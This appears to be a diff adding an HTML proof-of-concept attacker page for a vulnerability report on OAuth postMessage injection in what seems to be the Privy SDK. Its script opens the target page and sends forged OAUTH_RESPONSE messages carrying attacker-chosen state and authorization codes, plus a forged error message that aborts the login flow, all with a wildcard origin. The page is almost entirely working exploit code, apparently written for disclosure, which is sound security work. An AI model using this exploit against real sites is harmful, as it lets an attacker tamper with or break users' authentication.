@@ -1,0 +1,68 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Attacker Page — Report 5</title>
+  </head>
+  <body style="font-family: monospace; padding: 20px">
+    <h2>Report 5: OAuth postMessage Injection</h2>
+    <p>PRIVY_OAUTH_RESPONSE accepted without origin check</p>
+
+    <input id="victim-url" value="https://poc-privy.vercel.app" style="width: 300px" />
+    <br /><br />
+    <button id="btn-open">Open Victim Page</button>
+    <button id="btn-inject">Inject Fake OAuth Response</button>
+    <pre id="log"></pre>
+
+    <hr />
+    <p>Other PoCs:
+      <a href="index.html">Report 1</a> |
+      <a href="report3.html">Report 3</a> |
+      <a href="report4.html">Report 4</a>
+    </p>
+
+    <script>
+      var log = document.getElementById("log");
+      function print(msg) {
+        log.textContent += msg + "\n";
+      }
+      var victim = null;
+
+      document.getElementById("btn-open").onclick = function () {
+        var url = document.getElementById("victim-url").value;
+        victim = window.open(url, "victim", "width=700,height=600");
+        print("Opened victim at " + url);
+      };
+
+      document.getElementById("btn-inject").onclick = function () {
+        if (!victim) {
+          print("Open victim first");
+          return;
+        }
+
+        var payload = {
+          type: "PRIVY_OAUTH_RESPONSE",
+          stateCode: "attacker-injected-state",
+          authorizationCode: "attacker-injected-auth-code",
+        };
+
+        victim.postMessage(payload, "*");
+        print("Sent forged PRIVY_OAUTH_RESPONSE:");
+        print("  stateCode: " + payload.stateCode);
+        print("  authorizationCode: " + payload.authorizationCode);
+        print("  from origin: " + location.origin);
+        print("");
+        print("The SDK handler accepts this without origin check.");
+        print("(But Apple CloudKit messages DO get origin checked)");
+
+        setTimeout(function () {
+          victim.postMessage(
+            { type: "PRIVY_OAUTH_ERROR", error: "attacker-injected-error" },
+            "*"
+          );
+          print("");
+          print("Also sent PRIVY_OAUTH_ERROR — aborts active OAuth flow");
+        }, 1000);
+      };
+    </script>
+  </body>
+</html>
